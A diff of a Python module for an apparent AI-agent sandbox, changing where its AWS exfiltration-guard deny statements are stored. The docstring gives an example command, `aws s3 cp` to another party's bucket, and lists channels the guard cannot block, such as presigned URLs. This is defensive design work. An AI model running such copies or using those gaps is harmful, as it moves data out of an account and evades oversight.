@@ -1,6 +1,6 @@
 """
-Exfiltration guard: denies, in the inline session policy, against moving data
-out of an account through AWS's own APIs.
+Exfiltration guard: denies, in the session's guard layer (policies.guard_layers),
+against moving data out of an account through AWS's own APIs.
 
 The network allowlist (egress.py) cannot see these: `aws s3 cp s3://ours/x
 s3://theirs/x` is a call to an AWS endpoint the session needs anyway, and the
@@ -39,8 +39,8 @@ an attribute, KMS grants, secrets' or other services' resource policies,
 backups copied to other accounts, log subscriptions, a public endpoint the
 agent deploys) still moves data out, and an upload signed with someone else's
 keys (a presigned URL) is no AWS call of the session at all: only the network
-allowlist sees it. Like the escalation guard, the statements have a budget
-(EXFILTRATION_BUDGET) of the 2048 inline characters.
+allowlist sees it. Like the escalation guard's, the statements share the guard
+layer's 2,048 characters, not the session policy's.
 """
 
 from typing import Any
@@ -55,9 +55,6 @@ EXFILTRATION_OFF = "off"
 EXFILTRATION_ORG = "org"
 EXFILTRATION_ACCOUNT = "account"
 EXFILTRATION_LEVELS = (EXFILTRATION_OFF, EXFILTRATION_ORG, EXFILTRATION_ACCOUNT)
-
-# What the statements may take of the 2048-character inline policy (compact JSON).
-EXFILTRATION_BUDGET = 768
 
 # An account id of the right length, for the cost shown before any account is known.
 SAMPLE_ACCOUNT = "123456789012"
@@ -109,7 +106,7 @@ def exfiltration_deny(account_id: str, level: str = EXFILTRATION_ACCOUNT) -> lis
 
 
 def exfiltration_cost(level: str = EXFILTRATION_ACCOUNT) -> int:
-    """What the statements take of the inline policy at `level` (an account id is always 12 digits)."""
+    """What the statements take of the guard layer at `level` (an account id is always 12 digits)."""
     return deny_chars(exfiltration_deny(SAMPLE_ACCOUNT, level)) if level != EXFILTRATION_OFF else 0
 
 
